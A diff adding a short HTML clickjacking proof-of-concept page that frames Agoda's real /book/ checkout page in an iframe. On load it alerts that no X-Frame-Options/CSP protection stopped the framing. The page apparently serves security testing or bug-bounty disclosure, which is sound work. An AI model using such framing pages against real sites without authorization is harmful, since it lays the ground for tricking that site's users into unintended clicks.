@@ -1,0 +1,16 @@
+<!DOCTYPE html>
+<html>
+<head><title>Clickjacking PoC - Agoda</title></head>
+<body>
+  <h1>Clickjacking Test - Agoda /book/</h1>
+  <div style="position:relative;width:100%;height:600px;border:4px solid red;">
+    <iframe id="testFrame" src="https://www.agoda.com/book/" style="width:100%;height:100%;border:none;"></iframe>
+  </div>
+  <script>
+    document.getElementById('testFrame').addEventListener('load', function() {
+      document.title = "LOADED - Vulnerable";
+      alert('Frame loaded successfully - no X-Frame-Options/CSP protection');
+    });
+  </script>
+</body>
+</html>
